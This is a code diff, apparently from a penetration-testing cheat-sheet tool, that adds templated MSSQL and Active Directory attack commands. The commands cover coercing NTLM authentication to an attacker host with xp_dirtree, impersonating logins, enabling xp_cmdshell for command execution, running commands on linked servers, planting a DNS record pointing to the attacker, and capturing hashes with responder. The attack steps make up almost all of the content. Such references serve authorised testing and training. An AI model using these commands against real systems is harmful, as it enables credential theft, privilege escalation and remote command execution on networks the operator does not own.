@@ -395,31 +395,68 @@ enum4linux-ng -A -u '{{DOMAIN}}'/'{{USERNAME}}' -p '{{PASSWORD}}' {{RHOST}}`,
 mssqlclient.py -windows-auth '{{DOMAIN}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}}
 
 ##### WITHIN interactive mode
-# 1A. list directory structure on current host
+# 1. list directory structure on current host
 xp_dirtree 'C:\\'
 
-# 1B. perform an ntlm-relay attack
+# 2. perform an ntlm-relay attack
 xp_dirtree //{{LHOST}}/randomShare
 
-# 1C. check if you can impersonate a user (CHECK THIS FOR ALL USERS YOU HAVE!)
+# 3. check if you can impersonate a user (CHECK THIS FOR ALL USERS YOU HAVE!)
 SELECT distinct b.name FROM sys.server_permissions a INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id WHERE a.permission_name = 'IMPERSONATE';
 
 # impersonate that user (if possible)
 EXECUTE AS LOGIN = '<TARGET-USERNAME>';
 
-# 1D. execute a command using xp_cmdshell
+# 4. execute a command using xp_cmdshell
 xp_cmdshell 'whoami'
 
-#### enabling xp_cmdshell if it is disabled
+# enabling xp_cmdshell if it is disabled
 EXEC sp_configure 'show advanced options', 1;
 RECONFIGURE;
 EXEC sp_configure 'xp_cmdshell', 1;
 RECONFIGURE;
 
-#### disabling xp_cmdshell again (if needed)
+# disabling xp_cmdshell again (if needed)
 EXEC sp_configure 'xp_cmdshell', 0;
 EXEC sp_configure 'show advanced options', 0;
-RECONFIGURE;`,
+RECONFIGURE;
+
+# 5. enumerate SQL links
+enum_links;
+EXEC sp_linkedservers;
+SELECT name FROM sys.servers;
+
+# note the linked servers (SRV_NAME)
+...
+
+# execute a command on the linked server (replace SRV_NAME with the name of the linked server)
+EXECUTE ('whoami') AT [SQL07]
+
+# ALTERNATIVE OPTIONS 'enumerate SQL links:
+# 5A - 1. dump the DNS records of the domain
+adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile dns_records.csv
+
+# 5A - 2. create a dns record as the linked server (if not already present - within bash/shell environment)
+dnstool.py -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --record '__DNS_A_RECORD_TO_BE_INSERTED__' --action add -t A --data {{LHOST}} {{RHOST}}
+ 
+# 5A - 3. setup responder
+responder -I {{NIC}} -Pv
+
+# 5A - 4. execute a command on the linked server
+EXEC ('SELECT 1') AT [SQL07]
+
+# 5A - 5. intercept the response
+...
+
+##### WITHIN interactive mode
+ `,
+                code_language: bash,
+            },
+            {
+                title: "adidnsdump - dns enumeration",
+                description: "Use adidnsdump to dump the DNS records of the domain.",
+                code: `# 1. dump all DNS records, outfile to CSV
+adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile dns_records.csv`,
                 code_language: bash,
             },
         ]
